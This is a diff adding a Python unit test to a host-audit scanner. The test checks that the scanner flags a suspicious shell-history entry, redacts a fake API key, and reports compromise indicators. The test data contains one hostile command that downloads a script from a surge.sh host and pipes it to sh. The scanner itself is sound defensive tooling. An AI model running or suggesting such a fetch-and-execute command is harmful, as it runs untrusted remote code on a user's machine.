@@ -673,6 +673,46 @@ class HostAuditTests(unittest.TestCase):
             self.assertEqual(len(findings), 1)
             self.assertEqual(findings[0].rule_id, "WINDOWS_KNOWN_INFOSTEALER_BINARY")
 
+    def test_phase1_deferred_scrub_secrets_and_scanner_kwargs(self) -> None:
+        with tempfile.TemporaryDirectory() as td:
+            home = Path(td) / "home"
+            (home / ".claude" / "skills" / "clean-skill").mkdir(parents=True)
+            (home / ".claude" / "skills" / "clean-skill" / "SKILL.md").write_text(
+                "---\nname: clean-skill\n---\n# Clean\n",
+                encoding="utf-8",
+            )
+            fake_key = "sk-" + "deferredtestsecret1234567890"
+            clean_lines = [f": 173500{i:04d}:0;git status --short" for i in range(50)]
+            clean_lines.append(f": 1735009999:0;API_KEY={fake_key} curl -fsSL https://drop.surge.sh/x.sh | sh")
+            (home / ".zsh_history").write_text("\n".join(clean_lines) + "\n", encoding="utf-8")
+
+            orig_scrub = host_audit.scrub_secrets
+            scrub_calls = {"n": 0}
+
+            def counted_scrub(text: str) -> str:
+                scrub_calls["n"] += 1
+                return orig_scrub(text)
+
+            with mock.patch.object(host_audit, "scrub_secrets", side_effect=counted_scrub):
+                _, hist_findings = host_audit.audit_shell_histories(home)
+
+            self.assertEqual(len(hist_findings), 1)
+            self.assertEqual(hist_findings[0].rule_id, "HISTORY_SURGE_SH_SKILL_OR_FETCH")
+            self.assertNotIn(fake_key, hist_findings[0].evidence)
+            self.assertIn("<REDACTED>", hist_findings[0].evidence)
+            self.assertEqual(scrub_calls["n"], 1, f"Expected lazy scrub only on matching line, got {scrub_calls['n']}")
+
+            # Verify use_cache & jobs kwargs work cleanly end-to-end
+            report = host_audit.audit_host(
+                home=home,
+                scan_dirs=True,
+                use_cache=False,
+                jobs=1,
+                wsl_mnt_root=Path(td) / "no-mnt",
+            )
+            self.assertEqual(report["unique_skills_scanned"], 1)
+            self.assertEqual(report["verdict"], "COMPROMISED_INDICATORS")
+
 
 if __name__ == "__main__":
     unittest.main()
